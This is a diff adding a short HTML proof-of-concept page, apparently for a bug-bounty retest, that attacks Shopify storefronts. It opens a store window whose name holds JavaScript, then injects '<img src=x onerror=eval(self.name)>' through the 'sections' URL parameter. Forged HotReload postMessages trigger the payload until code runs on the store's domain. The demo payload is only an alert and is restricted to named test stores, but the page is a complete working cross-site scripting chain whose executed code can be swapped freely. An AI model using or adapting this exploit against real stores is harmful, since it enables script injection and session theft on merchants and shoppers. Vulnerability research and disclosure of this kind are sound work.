@@ -1,0 +1,30 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>PoC 3386 retest, alert only</title>
+<h3>Attacker's page (security test, own dev stores only)</h3>
+<p>Same steps as draft 1119, but the script only shows an alert. Fragment: #STORE,THEMEID,attack|control</p>
+<button id="go" style="font-size:20px;padding:12px">Open the store</button>
+<pre id="log" style="white-space:pre-wrap;font-size:16px;line-height:1.5"></pre>
+<script>
+const [store, theme, mode] = location.hash.slice(1).split(',');
+const log = s => document.getElementById('log').textContent += s + '\n';
+if (!/^xenoids-sh4-[abc]$/.test(store)) { log('own test stores only'); throw 1; }
+const origin = 'https://' + store + '.myshopify.com';
+const CODE = "if(!self.zqran){self.zqran=1;opener.postMessage({zq:'script runs on '+document.domain},'*');alert(document.domain)}";
+const P = mode === 'control' ? '<i>zqcontrol</i>' : '<img src=x onerror=eval(self.name)>';
+let done = 0;
+addEventListener('message', e => { if (e.origin === origin && e.data && e.data.zq) { done = 1; log('from ' + new URL(e.origin).host + ': ' + e.data.zq); } });
+document.getElementById('go').onclick = () => {
+  const w = window.open(origin + '/?preview_theme_id=' + theme, CODE);
+  setTimeout(() => { w.location = origin + '/?sections=' + encodeURIComponent(P) + '&x;sections'; }, 4000);
+  log('store window opened');
+  let n = 0;
+  const t = setInterval(() => {
+    if (done || ++n > (mode === 'control' ? 1 : 4)) return clearInterval(t);
+    w.postMessage({ type: 'StorefrontMessage::HotReload', payload: {
+      version: '1', themeId: theme, type: 'update', sync: 'remote', key: 'sections/zq.liquid',
+      payload: { sectionNames: ['header', 'header_section'] } } }, origin);
+  }, 7000);
+};
+</script>
